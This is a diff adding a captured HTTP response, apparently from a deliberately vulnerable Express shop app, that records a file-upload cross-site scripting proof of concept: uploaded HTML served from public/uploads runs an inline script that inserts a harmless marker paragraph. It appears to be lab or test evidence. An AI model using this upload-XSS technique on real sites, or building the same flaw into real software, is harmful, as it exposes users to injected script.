@@ -1,0 +1,22 @@
+HTTP/1.1 200 OK
+X-Powered-By: Express
+Accept-Ranges: bytes
+Cache-Control: public, max-age=0
+Last-Modified: Sat, 27 Jun 2026 13:22:56 GMT
+ETag: W/"e6-19f093f5fcc"
+Content-Type: text/html; charset=UTF-8
+Content-Length: 230
+Set-Cookie: connect.sid=s%3Avulnshop-session-1026.huvakT4%2F9kQ8dyniBhGraByPtPFdmgVrSQ41f2g9ero; Path=/
+Date: Sat, 27 Jun 2026 13:22:56 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+<!doctype html>
+<html>
+<body>
+  <h1>Uploaded HTML executed from public/uploads</h1>
+  <script>
+    document.body.insertAdjacentHTML('beforeend', '<p id="upload-xss">File upload XSS PoC executed.</p>');
+  </script>
+</body>
+</html>
